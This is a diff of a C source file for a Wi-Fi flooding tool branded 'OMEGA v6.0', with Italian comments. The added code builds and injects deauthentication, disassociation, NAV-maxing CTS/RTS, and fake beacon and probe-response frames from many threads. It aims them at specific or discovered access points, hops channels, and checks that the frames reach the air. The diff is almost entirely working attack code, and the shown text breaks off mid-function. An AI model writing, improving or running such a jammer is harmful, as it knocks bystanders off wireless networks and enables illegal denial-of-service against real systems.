@@ -2,6 +2,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <stdarg.h>
 #include <sys/socket.h>
 #include <linux/if_packet.h>
 #include <net/ethernet.h>
@@ -17,548 +18,934 @@
 #include <sys/mman.h>
 #include <errno.h>
 #include <linux/if_ether.h>
+#include <dirent.h>
+#include <ctype.h>
+#include <sys/wait.h>
 
+// ======================== CONFIG ========================
+#define MAX_THREADS           32
+#define MAX_CHANNELS          128
+#define MAX_DISCOVERED_BSSID  200
+#define SNDBUF_SIZE           (16 * 1024 * 1024)
+#define RADIOTAP_LEN          18
 
-#define RT_HDR \
-    0x00, 0x00, 0x12, 0x00, 0x2e, 0x48, 0x00, 0x00, \
-    0x00, 0x02, 0x6c, 0x09, 0xa0, 0x00, 0xbe, 0x01, \
-    0x08, 0x00  // Byte 16-17: TX Flags (0x0008 = No-ACK)
+typedef enum {
+    FRAME_CTS      = 0,
+    FRAME_RTS      = 1,
+    FRAME_DEAUTH   = 2,
+    FRAME_DISASSOC = 3,
+    FRAME_BEACON   = 4,
+    FRAME_PROBE    = 5,
+    FRAME_COUNT
+} frame_type_t;
 
-// ======================== PACCHETTI ========================
-
-unsigned char cts_sniper[] = {
-    RT_HDR,
-    0xc4, 0x00,                         // FC: CTS
-    0xff, 0x7f,                         // Duration: 32767us (Max NAV timer)
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff  // RA: broadcast
+// frame_names used by frame_type_t enum, keep for gdb/symbols
+static const char *frame_names[] __attribute__((unused)) = {
+    "CTS", "RTS", "DEAUTH", "DISASSOC", "BEACON", "PROBE"
 };
 
-
-unsigned char rts_sniper[] = {
-    RT_HDR,
-    0xb4, 0x00,                         // FC: RTS
-    0xff, 0x7f,                         // Duration: 32767us
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff, // RA
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff  // TA
+// ======================== RADIOTAP ========================
+static unsigned char radiotap_base[] = {
+    0x00, 0x00,                    // revision, pad
+    0x12, 0x00,                    // length = 18
+    0x2e, 0x48, 0x00, 0x00,       // present: flags, rate, channel, fhss, txpower
+    0x00,                          // flags
+    0x02,                          // rate: 1Mbps
+    0x6c, 0x09, 0xa0, 0x00,       // channel: 2412MHz, 2GHz
+    0x00, 0x00,                    // fhss
+    0x10,                          // txpower (varies by chipset)
+    0x08, 0x00                     // TX flags: No-ACK
 };
 
+static unsigned char radiotap_buf[RADIOTAP_LEN];
+static int radiotap_txpower = 12; // default dBm
 
-unsigned char deauth_killer[] = {
-    RT_HDR,
-    0xc0, 0x00,                         // FC: Deauth
-    0x3a, 0x01,                         // Duration
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff, // DA
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff, // SA
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff, // BSSID
-    0x00, 0x00,                         // Seq
-    0x07, 0x00                          // Reason code 7 (Class 3 frame from non-assoc STA)
-};
-
-unsigned char disassoc_killer[] = {
-    RT_HDR,
-    0xa0, 0x00,                         // FC: Disassoc
-    0x3a, 0x01,                         // Duration
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-    0x00, 0x00,
-    0x06, 0x00                          // Reason 6 (Class 2 frame from non-auth STA)
-};
-
-// ======================== COLORI ========================
-#define RED     "\x1b[31m"
-#define GREEN   "\x1b[32m"
-#define YELLOW  "\x1b[33m"
-#define BLUE    "\x1b[34m"
-#define MAGENTA "\x1b[35m"
-#define CYAN    "\x1b[36m"
-#define RESET   "\x1b[0m"
-#define BOLD    "\x1b[1m"
-
-// ======================== CANALI ========================
-int channels[100] = {
-    1,6,11,1,6,11,1,6,11,1,6,11,  // 2.4GHz 
-    36,40,44,48,149,153,157,161,165  // 5GHz
-};
-int num_channels = 21;
-int num_threads_default = 2;
-
-volatile int running = 1;
-volatile int hopping = 0; 
-int current_chan = 1;
-unsigned long long global_total = 0;
-unsigned char target_bssid[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
-int targeted = 0;
-FILE *log_fp = NULL;
-
-unsigned char discovered_bssids[100][6];
-int num_discovered_bssids = 0;
-char ifname_global[IFNAMSIZ];
-int global_ifindex = 0;
-
+// ======================== FRAME TEMPLATES ========================
 typedef struct {
-    unsigned char *data;
-    int len;
-    char *name;
-} packet_def;
+    unsigned char data[512];
+    int           len;
+} frame_template_t;
 
-packet_def packets[] = {
-    {cts_sniper,       sizeof(cts_sniper),      "CTS"},
-    {rts_sniper,       sizeof(rts_sniper),      "RTS"},
-    {deauth_killer,    sizeof(deauth_killer),   "DEAUTH"},
-    {disassoc_killer,  sizeof(disassoc_killer), "DISASSOC"},
-};
-int num_packet_types = sizeof(packets) / sizeof(packets[0]);
+static frame_template_t frame_templates[FRAME_COUNT];
 
-// ======================== APPLICA BSSID TARGET ========================
-void apply_target(unsigned char *buf, int len, unsigned char *mac) {
+static void build_frames(void) {
+    unsigned char *p;
 
-    int freq = 2412;
-    if (current_chan >= 1 && current_chan <= 14) {
-        freq = (current_chan == 14) ? 2484 : 2407 + (current_chan * 5);
-        buf[12] = 0x20; buf[13] = 0x04; // 2GHz spectrum flags
-    } else if (current_chan >= 32 && current_chan <= 177) {
-        freq = 5000 + (current_chan * 5);
-        buf[12] = 0x40; buf[13] = 0x01; // 5GHz spectrum flags
-    }
-    buf[10] = freq & 0xFF;
-    buf[11] = (freq >> 8) & 0xFF;
+    // --- CTS ---
+    memset(&frame_templates[FRAME_CTS], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_CTS].data + RADIOTAP_LEN;
+    p[0] = 0xc4; p[1] = 0x00;
+    p[2] = 0xff; p[3] = 0x7f;
+    memset(p + 4, 0xff, 6);
+    frame_templates[FRAME_CTS].len = RADIOTAP_LEN + 10;
 
-    if (!mac) return;
-    unsigned char *wlan = buf + 18;
-    unsigned char fc = wlan[0];
-    
-    // Per deauth e disassoc: SA e BSSID sono il router
-    if (fc == 0xc0 || fc == 0xa0) {
-        memcpy(wlan + 10, mac, 6);   // SA
-        memcpy(wlan + 16, mac, 6);   // BSSID
-    }
-    // Per CTS: RA (Recipient)
-    else if (fc == 0xc4) {
-        memcpy(wlan + 4, mac, 6);
-    }
-    // Per RTS: RA (Recipient), TA 
-    else if (fc == 0xb4) {
-        memcpy(wlan + 4, mac, 6);
-        memcpy(wlan + 10, mac, 6);
-    }
+    // --- RTS ---
+    memset(&frame_templates[FRAME_RTS], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_RTS].data + RADIOTAP_LEN;
+    p[0] = 0xb4; p[1] = 0x00;
+    p[2] = 0xff; p[3] = 0x7f;
+    memset(p + 4, 0xff, 6);
+    memset(p + 10, 0xff, 6);
+    frame_templates[FRAME_RTS].len = RADIOTAP_LEN + 16;
+
+    // --- Deauth ---
+    memset(&frame_templates[FRAME_DEAUTH], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_DEAUTH].data + RADIOTAP_LEN;
+    p[0] = 0xc0; p[1] = 0x00;
+    p[2] = 0x3a; p[3] = 0x01;
+    memset(p + 4, 0xff, 6);
+    memset(p + 10, 0xff, 6);
+    memset(p + 16, 0xff, 6);
+    p[22] = 0x00; p[23] = 0x00;
+    p[24] = 0x07; p[25] = 0x00;
+    frame_templates[FRAME_DEAUTH].len = RADIOTAP_LEN + 26;
+
+    // --- Disassoc ---
+    memset(&frame_templates[FRAME_DISASSOC], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_DISASSOC].data + RADIOTAP_LEN;
+    p[0] = 0xa0; p[1] = 0x00;
+    p[2] = 0x3a; p[3] = 0x01;
+    memset(p + 4, 0xff, 6);
+    memset(p + 10, 0xff, 6);
+    memset(p + 16, 0xff, 6);
+    p[22] = 0x00; p[23] = 0x00;
+    p[24] = 0x06; p[25] = 0x00;
+    frame_templates[FRAME_DISASSOC].len = RADIOTAP_LEN + 26;
+
+    // --- Beacon (minimal template, extended per-packet) ---
+    memset(&frame_templates[FRAME_BEACON], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_BEACON].data + RADIOTAP_LEN;
+    p[0] = 0x80; p[1] = 0x00;
+    p[2] = 0x00; p[3] = 0x00;
+    memset(p + 4, 0xff, 6);
+    memset(p + 10, 0xff, 6);
+    memset(p + 16, 0x00, 6);
+    p[22] = 0x00; p[23] = 0x00;
+    p[32] = 0x64; p[33] = 0x00;
+    p[34] = 0x04; p[35] = 0x00;
+    frame_templates[FRAME_BEACON].len = RADIOTAP_LEN + 36;
+
+    // --- Probe Resp (placeholder, same as beacon base) ---
+    memset(&frame_templates[FRAME_PROBE], 0, sizeof(frame_template_t));
+    p = frame_templates[FRAME_PROBE].data + RADIOTAP_LEN;
+    p[0] = 0x50; p[1] = 0x00;
+    p[2] = 0x00; p[3] = 0x00;
+    memset(p + 4, 0xff, 6);
+    memset(p + 10, 0xff, 6);
+    memset(p + 16, 0x00, 6);
+    p[22] = 0x00; p[23] = 0x00;
+    p[32] = 0x64; p[33] = 0x00;
+    p[34] = 0x04; p[35] = 0x00;
+    frame_templates[FRAME_PROBE].len = RADIOTAP_LEN + 36;
 }
 
-// ======================== FUNZIONI ========================
-void check_root() {
-    if (getuid() != 0) {
-        fprintf(stderr, RED BOLD "[!] SERVE ROOT.\n" RESET);
-        exit(1);
-    }
+// ======================== STATO ========================
+static volatile int running = 1;
+static int g_num_threads = 4;
+static int g_hold_ms = 1000;
+static int g_channels[MAX_CHANNELS];
+static int g_num_channels = 0;
+static volatile int g_current_chan = 1;
+static volatile int g_hopping = 0;
+static char g_ifname[IFNAMSIZ];
+static int g_ifindex = 0;
+static unsigned char g_target_bssid[6];
+static volatile int g_targeted = 0;
+static volatile int g_verify = 1;
+static unsigned char g_discovered_bssids[MAX_DISCOVERED_BSSID][6];
+static int g_num_discovered = 0;
+
+// Stats aggregates (main thread writes, display reads)
+static volatile unsigned long long g_total_attempted = 0;
+static volatile unsigned long long g_total_sent = 0;
+static volatile unsigned long long g_total_errors = 0;
+static volatile unsigned long long g_verified_on_air = 0;
+static volatile unsigned long long g_verification_fails = 0;
+static volatile unsigned long long g_peak_pps = 0;
+
+static FILE *g_log = NULL;
+static int g_sigint_count = 0;
+static char g_driver_name[64] = "unknown";
+
+// ======================== UTILITY ========================
+static void die(const char *msg) {
+    fprintf(stderr, "\x1b[31m[!] %s: %s\x1b[0m\n", msg, strerror(errno));
+    exit(1);
 }
 
-int interface_exists(const char *ifname) {
-    struct ifreq ifr;
-    int s = socket(AF_INET, SOCK_DGRAM, 0);
-    if (s < 0) return 0;
-    strncpy(ifr.ifr_name, ifname, IFNAMSIZ);
-    int res = ioctl(s, SIOCGIFFLAGS, &ifr);
-    close(s);
-    return (res != -1);
-}
-
-float get_cpu_temperature() {
-    FILE *fp = fopen("/sys/class/thermal/thermal_zone0/temp", "r");
-    if (!fp) return 0.0f;
-    int temp;
-    if (fscanf(fp, "%d", &temp) != 1) temp = 0;
-    fclose(fp);
-    return temp / 1000.0f;
-}
-
-long long current_time_ms() {
+static long long now_ms(void) {
     struct timespec ts;
     clock_gettime(CLOCK_MONOTONIC, &ts);
     return (long long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
 }
 
-void parse_mac(const char *mac_str, unsigned char *mac_out) {
-    sscanf(mac_str, "%hhx:%hhx:%hhx:%hhx:%hhx:%hhx",
-           &mac_out[0], &mac_out[1], &mac_out[2],
-           &mac_out[3], &mac_out[4], &mac_out[5]);
+static void parse_mac(const char *s, unsigned char *out) {
+    sscanf(s, "%hhx:%hhx:%hhx:%hhx:%hhx:%hhx",
+           &out[0], &out[1], &out[2], &out[3], &out[4], &out[5]);
 }
 
-void print_banner() {
-    printf("\033[2J\033[H");
-    printf(CYAN BOLD);
-    printf("  ██████╗ ███╗   ███╗███████╗ ██████╗  █████╗ \n");
-    printf(" ██╔═══██╗████╗ ████║██╔════╝██╔════╝ ██╔══██╗\n");
-    printf(" ██║   ██║██╔████╔██║█████╗  ██║  ███╗███████║\n");
-    printf(" ██║   ██║██║╚██╔╝██║██╔══╝  ██║   ██║██╔══██║\n");
-    printf(" ╚██████╔╝██║ ╚═╝ ██║███████╗╚██████╔╝██║  ██║\n");
-    printf("  ╚═════╝ ╚═╝     ╚═╝╚══════╝ ╚═════╝ ╚═╝  ╚═╝\n");
-    printf("         " RED "OMEGA v6.0 " CYAN " - By Marchy\n" RESET);
-    printf("------------------------------------------------\n");
+static void mac_str(const unsigned char *m, char *buf) {
+    sprintf(buf, "%02x:%02x:%02x:%02x:%02x:%02x",
+            m[0], m[1], m[2], m[3], m[4], m[5]);
 }
 
-int sigint_count = 0;
-void signal_handler(int sig) {
-    sigint_count++;
-    if (sigint_count >= 2) {
-        printf(RED "\n[!] USCITA FORZATA.\n" RESET);
-        _exit(1);
+static float get_cpu_temp(void) {
+    FILE *fp = fopen("/sys/class/thermal/thermal_zone0/temp", "r");
+    if (!fp) return 0.0f;
+    int t = 0;
+    fscanf(fp, "%d", &t);
+    fclose(fp);
+    return t / 1000.0f;
+}
+
+// ======================== CHIPSET DETECTION ========================
+static const char *detect_driver(const char *ifname) {
+    static char driver[64];
+    char path[256];
+    snprintf(path, sizeof(path), "/sys/class/net/%s/device/uevent", ifname);
+    FILE *fp = fopen(path, "r");
+    if (!fp) {
+        snprintf(driver, sizeof(driver), "unknown");
+        return driver;
     }
-    running = 0;
-    printf(YELLOW "\n[*] CTRL+C Chiusura in corso... (Premi ancora per forzare)\n" RESET);
+    char line[128];
+    driver[0] = 0;
+    while (fgets(line, sizeof(line), fp)) {
+        if (strncmp(line, "DRIVER=", 7) == 0) {
+            strncpy(driver, line + 7, sizeof(driver) - 1);
+            driver[strcspn(driver, "\n")] = 0;
+            break;
+        }
+    }
+    fclose(fp);
+    if (!driver[0]) snprintf(driver, sizeof(driver), "unknown");
+    return driver;
+}
+
+static void init_radiotap(const char *driver) {
+    memcpy(radiotap_buf, radiotap_base, RADIOTAP_LEN);
+
+    char low[64];
+    strncpy(low, driver, sizeof(low) - 1);
+    low[sizeof(low) - 1] = 0;
+    for (int i = 0; low[i]; i++) low[i] = tolower((unsigned char)low[i]);
+
+    if (strstr(low, "ar9271") || strstr(low, "ath9k") || strstr(low, "ath9k_htc")) {
+        radiotap_txpower = 20;
+        printf("\x1b[32m[+] Chipset: %s — radiotap AR9271 (20dBm, No-ACK)\x1b[0m\n", driver);
+    } else if (strstr(low, "rt5572") || strstr(low, "rt2800") || strstr(low, "ralink")) {
+        radiotap_txpower = 16;
+        printf("\x1b[32m[+] Chipset: %s — radiotap Ralink (16dBm, No-ACK)\x1b[0m\n", driver);
+    } else if (strstr(low, "mt76") || strstr(low, "mediatek") || strstr(low, "mt7921")) {
+        radiotap_txpower = 16;
+        printf("\x1b[33m[+] Chipset: %s — radiotap Mediatek-compat (16dBm, No-ACK)\x1b[0m\n", driver);
+    } else {
+        radiotap_txpower = 12;
+        printf("\x1b[33m[+] Chipset: %s — radiotap generico (12dBm, No-ACK)\x1b[0m\n", driver);
+    }
+
+    radiotap_buf[16] = (unsigned char)radiotap_txpower;
+}
+
+// ======================== INTERFACCIA ========================
+static int iface_exists(const char *name) {
+    struct ifreq ifr;
+    int s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s < 0) return 0;
+    strncpy(ifr.ifr_name, name, IFNAMSIZ);
+    int res = ioctl(s, SIOCGIFFLAGS, &ifr);
+    close(s);
+    return (res >= 0);
+}
+
+static int safe_cmd(const char *fmt, ...) {
+    char cmd[512];
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(cmd, sizeof(cmd), fmt, ap);
+    va_end(ap);
+    return WEXITSTATUS(system(cmd));
+}
+
+static int set_monitor_mode(const char *ifname, int enable) {
+    if (enable) {
+        safe_cmd("ip link set %s down", ifname);
+        usleep(100000);
+        int ret = safe_cmd("iw dev %s set type monitor", ifname);
+        safe_cmd("ip link set %s up", ifname);
+        usleep(200000);
+        return ret;
+    }
+    safe_cmd("ip link set %s down", ifname);
+    safe_cmd("iw dev %s set type managed", ifname);
+    safe_cmd("ip link set %s up", ifname);
+    safe_cmd("systemctl start NetworkManager 2>/dev/null");
+    return 0;
+}
+
+static void set_channel(const char *ifname, int chan) {
+    safe_cmd("iw dev %s set channel %d", ifname, chan);
+}
+
+// ======================== BSSID DISCOVERY ========================
+static int discover_bssids(void) {
+    g_num_discovered = 0;
+    FILE *fp = popen("nmcli -f BSSID,CHAN dev wifi 2>/dev/null | tail -n +2", "r");
+    if (!fp) return 0;
+
+    char line[256];
+    int temp_channels[MAX_CHANNELS];
+    int temp_count = 0;
+
+    while (fgets(line, sizeof(line), fp)) {
+        char bssid[32];
+        int chan;
+        if (sscanf(line, "%31s %d", bssid, &chan) == 2) {
+            if (chan > 0 && temp_count < MAX_CHANNELS) {
+                int dup = 0;
+                for (int i = 0; i < temp_count; i++)
+                    if (temp_channels[i] == chan) { dup = 1; break; }
+                if (!dup) temp_channels[temp_count++] = chan;
+            }
+            if (g_num_discovered < MAX_DISCOVERED_BSSID)
+                parse_mac(bssid, g_discovered_bssids[g_num_discovered++]);
+        }
+    }
+    pclose(fp);
+
+    if (temp_count > 0) {
+        int fb[] = {36, 40, 44, 48, 149, 153, 157, 161, 165};
+        for (int i = 0; i < 9; i++) {
+            int dup = 0;
+            for (int j = 0; j < temp_count; j++)
+                if (temp_channels[j] == fb[i]) { dup = 1; break; }
+            if (!dup && temp_count < MAX_CHANNELS)
+                temp_channels[temp_count++] = fb[i];
+        }
+        g_num_channels = temp_count;
+        memcpy(g_channels, temp_channels, temp_count * sizeof(int));
+    } else {
+        int def[] = {1,6,11,1,6,11,1,6,11,1,6,11,36,40,44,48,149,153,157,161,165};
+        g_num_channels = 21;
+        memcpy(g_channels, def, sizeof(def));
+    }
+    return g_num_discovered;
+}
+
+// ======================== APPLY TARGET ========================
+static void apply_target(unsigned char *buf, int len, const unsigned char *mac) {
+    if (len < RADIOTAP_LEN + 4) return;
+    unsigned char *wlan = buf + RADIOTAP_LEN;
+    unsigned char fc = wlan[0];
+
+    // Update channel frequency in radiotap
+    int freq = 2412;
+    if (g_current_chan >= 1 && g_current_chan <= 14) {
+        freq = (g_current_chan == 14) ? 2484 : 2407 + (g_current_chan * 5);
+        buf[12] = 0x20; buf[13] = 0x04;
+    } else if (g_current_chan >= 32 && g_current_chan <= 177) {
+        freq = 5000 + (g_current_chan * 5);
+        buf[12] = 0x40; buf[13] = 0x01;
+    }
+    buf[10] = freq & 0xFF;
+    buf[11] = (freq >> 8) & 0xFF;
+
+    if (!mac) return;
+
+    if (fc == 0xc0 || fc == 0xa0) {
+        memcpy(wlan + 10, mac, 6);
+        memcpy(wlan + 16, mac, 6);
+    } else if (fc == 0xc4) {
+        memcpy(wlan + 4, mac, 6);
+    } else if (fc == 0xb4) {
+        memcpy(wlan + 4, mac, 6);
+        memcpy(wlan + 10, mac, 6);
+    } else if (fc == 0x80) {
+        memcpy(wlan + 16, mac, 6);
+    }
 }
 
 // ======================== THREAD FLOODER ========================
-void *flood_thread(void *arg) {
-    int tid = *(int *)arg;
-    unsigned int seed = time(NULL) ^ getpid() ^ (tid * 12345);
-    
-    // Ogni thread ha il suo socket dedicato per evitare contention
-    // Usiamo protocollo 0 per evitare di ricevere pacchetti (solo invio)
-    int thread_sock = socket(AF_PACKET, SOCK_RAW, 0);
-    if (thread_sock < 0) return NULL;
+typedef struct {
+    int tid;
+    unsigned long long local_attempted;
+    unsigned long long local_sent;
+    unsigned long long local_errors;
+} thread_ctx_t;
+
+static void *flood_thread(void *arg) {
+    thread_ctx_t *ctx = (thread_ctx_t *)arg;
+    unsigned int seed = time(NULL) ^ getpid() ^ (ctx->tid * 12345);
+
+    int sock = socket(AF_PACKET, SOCK_RAW, 0);
+    if (sock < 0) { ctx->local_errors++; return NULL; }
 
     struct sockaddr_ll sll;
     memset(&sll, 0, sizeof(sll));
     sll.sll_family = AF_PACKET;
-    sll.sll_ifindex = global_ifindex;
+    sll.sll_ifindex = g_ifindex;
     sll.sll_protocol = 0;
-    bind(thread_sock, (struct sockaddr *)&sll, sizeof(sll));
-
-    // Bypass del queuing discipline del kernel per massima velocità
-    int one = 1;
-    setsockopt(thread_sock, SOL_PACKET, PACKET_QDISC_BYPASS, &one, sizeof(one));
-    
-    // Buffer enorme
-    int sndbuf = 8 * 1024 * 1024;
-    setsockopt(thread_sock, SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
-
-    // Prepara buffer locali
-    unsigned char bufs[5][128];
-    int lens[5];
-    for (int i = 0; i < num_packet_types; i++) {
-        lens[i] = packets[i].len;
-        memcpy(bufs[i], packets[i].data, lens[i]);
+    if (bind(sock, (struct sockaddr *)&sll, sizeof(sll)) < 0) {
+        close(sock); ctx->local_errors++; return NULL;
     }
-    
+
+    int one = 1;
+    setsockopt(sock, SOL_PACKET, PACKET_QDISC_BYPASS, &one, sizeof(one));
+    int sndbuf = SNDBUF_SIZE;
+    setsockopt(sock, SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
+
+    // Local frame buffer with pre-applied radiotap
+    unsigned char bufs[FRAME_COUNT][512];
+    int lens[FRAME_COUNT];
+    for (int i = 0; i < FRAME_COUNT; i++) {
+        lens[i] = frame_templates[i].len;
+        memcpy(bufs[i], radiotap_buf, RADIOTAP_LEN);
+        memcpy(bufs[i] + RADIOTAP_LEN,
+               frame_templates[i].data + RADIOTAP_LEN,
+               lens[i] - RADIOTAP_LEN);
+    }
+
+    const char *ssid_alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789_-";
+
     while (running) {
-        while (hopping && running) usleep(1000);
-        
+        while (g_hopping && running) usleep(500);
+        if (!running) break;
 
-        unsigned char *mac_to_use = NULL;
-        if (targeted) mac_to_use = target_bssid;
-        else if (num_discovered_bssids > 0) mac_to_use = discovered_bssids[rand_r(&seed) % num_discovered_bssids];
+        const unsigned char *mac = NULL;
+        if (g_targeted) mac = g_target_bssid;
+        else if (g_num_discovered > 0)
+            mac = g_discovered_bssids[rand_r(&seed) % g_num_discovered];
 
+        // Burst
         for (int b = 0; b < 10 && running; b++) {
-            for (int type = 0; type < num_packet_types; type++) {
-                unsigned char buf[128];
-                memcpy(buf, bufs[type], lens[type]);
-                
-                if (mac_to_use) apply_target(buf, lens[type], mac_to_use);
-                
-                send(thread_sock, buf, lens[type], 0);
-                __sync_fetch_and_add(&global_total, 1);
+            for (int type = 0; type < FRAME_COUNT && running; type++) {
+                unsigned char buf[512];
+                int pklen = lens[type];
+                memcpy(buf, bufs[type], pklen);
+                memcpy(buf, radiotap_buf, RADIOTAP_LEN);
+
+                unsigned char *wlan = buf + RADIOTAP_LEN;
+                unsigned char fc = wlan[0];
+
+                // Beacon special handling
+                if (fc == 0x80) {
+                    // Random BSSID (locally administered)
+                    for (int i = 0; i < 6; i++)
+                        wlan[10 + i] = (unsigned char)(rand_r(&seed) & 0xFF);
+                    wlan[10] = (wlan[10] & 0xFE) | 0x02;  // locally administered
+                    memcpy(wlan + 16, wlan + 10, 6);
+
+                    // Timestamp
+                    unsigned long long ts = (unsigned long long)(now_ms() * 1024);
+                    memcpy(wlan + 24, &ts, 8);
+
+                    // SSID IE
+                    int ssid_len = (rand_r(&seed) % 10) + 1;
+                    int pos = 36;
+                    wlan[pos++] = 0x00;  // SSID
+                    wlan[pos++] = (unsigned char)ssid_len;
+                    for (int c = 0; c < ssid_len; c++)
+                        wlan[pos++] = ssid_alphabet[rand_r(&seed) % (sizeof(ssid_alphabet) - 1)];
+                    // Supported rates
+                    wlan[pos++] = 0x01; wlan[pos++] = 0x04;
+                    wlan[pos++] = 0x02; wlan[pos++] = 0x04;
+                    wlan[pos++] = 0x0b; wlan[pos++] = 0x16;
+                    // DS Params
+                    wlan[pos++] = 0x03; wlan[pos++] = 0x01;
+                    wlan[pos++] = (unsigned char)g_current_chan;
+                    // Country IE (optional, for chaos)
+                    wlan[pos++] = 0x07; wlan[pos++] = 0x03;
+                    wlan[pos++] = 'U'; wlan[pos++] = 'S';
+                    wlan[pos++] = 0x04;
+
+                    pklen = RADIOTAP_LEN + pos;
+                }
+                // Probe response: random BSSID + SSID
+                else if (fc == 0x50) {
+                    for (int i = 0; i < 6; i++)
+                        wlan[10 + i] = (unsigned char)(rand_r(&seed) & 0xFF);
+                    wlan[10] = (wlan[10] & 0xFE) | 0x02;
+                    memcpy(wlan + 16, wlan + 10, 6);
+
+                    int ssid_len = (rand_r(&seed) % 10) + 1;
+                    int pos = 36;
+                    wlan[pos++] = 0x00;
+                    wlan[pos++] = (unsigned char)ssid_len;
+                    for (int c = 0; c < ssid_len; c++)
+                        wlan[pos++] = ssid_alphabet[rand_r(&seed) % (sizeof(ssid_alphabet) - 1)];
+                    wlan[pos++] = 0x01; wlan[pos++] = 0x04;
+                    wlan[pos++] = 0x02; wlan[pos++] = 0x04;
+                    wlan[pos++] = 0x0b; wlan[pos++] = 0x16;
+                    pklen = RADIOTAP_LEN + pos;
+                }
+                else if (mac) {
+                    apply_target(buf, pklen, mac);
+                }
+
+                // Pad odd length
+                if (pklen & 1) buf[pklen++] = 0x00;
+
+                ctx->local_attempted++;
+                ssize_t ret = send(sock, buf, pklen, 0);
+                if (ret > 0) ctx->local_sent++;
+                else ctx->local_errors++;
             }
         }
-
-        usleep(1500);
+        usleep(800);
     }
-    close(thread_sock);
+
+    close(sock);
     return NULL;
 }
 
+// ======================== VERIFICATION THREAD ========================
+static void *verification_thread(void *arg) {
+    (void)arg;
+    int v_sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+    if (v_sock < 0) return NULL;
 
+    struct sockaddr_ll sll;
+    memset(&sll, 0, sizeof(sll));
+    sll.sll_family = AF_PACKET;
+    sll.sll_ifindex = g_ifindex;
+    sll.sll_protocol = htons(ETH_P_ALL);
+    if (bind(v_sock, (struct sockaddr *)&sll, sizeof(sll)) < 0) {
+        close(v_sock);
+        return NULL;
+    }
 
-void set_channel_iw(const char *ifname, int chan) {
-    char cmd[128];
-    snprintf(cmd, sizeof(cmd), "iw dev %s set channel %d 2>/dev/null", ifname, chan);
-    system(cmd);
+    int rcvbuf = 4 * 1024 * 1024;
+    setsockopt(v_sock, SOL_SOCKET, SO_RCVBUF, &rcvbuf, sizeof(rcvbuf));
+
+    struct timeval tv;
+    tv.tv_sec = 0;
+    tv.tv_usec = 100000;
+    setsockopt(v_sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+
+    unsigned char buf[512];
+    int consecutive_empty = 0;
+
+    while (running) {
+        int sniffed = 0;
+        long long t_start = now_ms();
+
+        // Sample for 250ms
+        while (running && (now_ms() - t_start) < 250) {
+            int len = recv(v_sock, buf, sizeof(buf), 0);
+            if (len <= 0) continue;
+            if (len < 30) continue;
+
+            // We need to find the 802.11 frame — it follows radiotap
+            // Radiotap header length is at bytes 2-3
+            if (len < 4) continue;
+            int rt_len = buf[2] | (buf[3] << 8);
+            if (rt_len < 8 || rt_len > len) continue;
+
+            unsigned char *wlan = buf + rt_len;
+            if (wlan[0] == 0xc0 || wlan[0] == 0xa0 ||
+                wlan[0] == 0xc4 || wlan[0] == 0xb4) {
+                sniffed++;
+            }
+        }
+
+        if (sniffed > 0) {
+            consecutive_empty = 0;
+            g_verified_on_air += sniffed;
+        } else {
+            consecutive_empty++;
+            if (consecutive_empty >= 4) {  // 1+ second with zero frames
+                g_verification_fails++;
+            }
+        }
+        usleep(50000);
+    }
+
+    close(v_sock);
+    return NULL;
+}
+
+// ======================== INJECTION TEST ========================
+static int run_injection_test(const char *ifname) {
+    printf("\n\x1b[33m[*] TEST INJECTION — invio 200 deauth frame di prova...\x1b[0m\n");
+
+    int sock = socket(AF_PACKET, SOCK_RAW, 0);
+    if (sock < 0) die("test socket");
+
+    struct sockaddr_ll sll;
+    memset(&sll, 0, sizeof(sll));
+    sll.sll_family = AF_PACKET;
+    sll.sll_ifindex = g_ifindex;
+    sll.sll_protocol = 0;
+    bind(sock, (struct sockaddr *)&sll, sizeof(sll));
+
+    int one = 1;
+    setsockopt(sock, SOL_PACKET, PACKET_QDISC_BYPASS, &one, sizeof(one));
+
+    unsigned char buf[128];
+    memcpy(buf, radiotap_buf, RADIOTAP_LEN);
+    memcpy(buf + RADIOTAP_LEN, frame_templates[FRAME_DEAUTH].data + RADIOTAP_LEN,
+           frame_templates[FRAME_DEAUTH].len - RADIOTAP_LEN);
+    int plen = frame_templates[FRAME_DEAUTH].len;
+    if (g_targeted) apply_target(buf, plen, g_target_bssid);
+
+    int success = 0, fail = 0;
+    for (int i = 0; i < 200; i++) {
+        ssize_t ret = send(sock, buf, plen, 0);
+        if (ret > 0) success++;
+        else fail++;
+        usleep(1000);
+    }
+    close(sock);
+
+    printf("  send() OK:  \x1b[32m%d\x1b[0m\n", success);
+    printf("  send() ERR: \x1b[31m%d\x1b[0m\n", fail);
+
+    // Launch tcpdump for 2 seconds
+    printf("\x1b[33m[*] Verifica con tcpdump per 2 secondi...\x1b[0m\n");
+    char cmd[256];
+    snprintf(cmd, sizeof(cmd),
+             "timeout 2 tcpdump -i %s -e -c 50 type mgt subtype deauth 2>/dev/null | wc -l",
+             ifname);
+    FILE *fp = popen(cmd, "r");
+    int heard = 0;
+    if (fp) {
+        fscanf(fp, "%d", &heard);
+        pclose(fp);
+    }
+
+    printf("\n\x1b[36m══════════════ TEST RISULTATI ══════════════\x1b[0m\n");
+    printf("  send() OK:   %d\n", success);
+    printf("  send() ERR:  %d\n", fail);
+    printf("  Su aria:     %d (tcpdump 2s)\n", heard);
